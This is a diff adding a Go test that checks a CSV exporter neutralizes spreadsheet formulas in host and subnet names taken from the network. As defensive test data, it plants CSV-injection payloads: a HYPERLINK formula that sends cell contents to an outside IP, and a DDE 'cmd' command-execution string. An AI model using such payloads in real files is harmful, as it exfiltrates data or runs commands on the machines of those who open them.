@@ -109,3 +109,42 @@ func parseCSV(t *testing.T, s string) [][]string {
 	}
 	return rows
 }
+
+// Names come from the network. A device that announces itself as a formula must
+// not have that formula run when the export is opened in a spreadsheet.
+func TestCSVNeutralizesFormulas(t *testing.T) {
+	hostile := `=HYPERLINK("http://198.51.100.9/?x="&A1,"click")`
+	snap := fixture()
+	snap.Hosts[0].DisplayName = hostile
+	snap.Hosts[0].Notes = "@SUM(1+1)"
+	snap.Subnets[0].Name = "+cmd|' /C calc'!A0"
+
+	for _, name := range Names() {
+		if !strings.HasSuffix(name, ".csv") {
+			continue
+		}
+		var buf bytes.Buffer
+		if _, err := Write(&buf, name, snap); err != nil {
+			t.Fatalf("Write(%s): %v", name, err)
+		}
+		for _, row := range parseCSV(t, buf.String()) {
+			for _, cell := range row {
+				if cell != "" && strings.ContainsRune("=+-@\t\r", rune(cell[0])) {
+					t.Errorf("%s: cell %q would be evaluated as a formula", name, cell)
+				}
+			}
+		}
+	}
+
+	rows := parseCSV(t, func() string {
+		var buf bytes.Buffer
+		Write(&buf, "hosts.csv", snap)
+		return buf.String()
+	}())
+	if got := rows[1][1]; got != "'"+hostile {
+		t.Errorf("display_name = %q, want the original text behind a quote", got)
+	}
+	if got := neutralizeFormula("10.0.0.20"); got != "10.0.0.20" {
+		t.Errorf("ordinary cell changed: %q", got)
+	}
+}
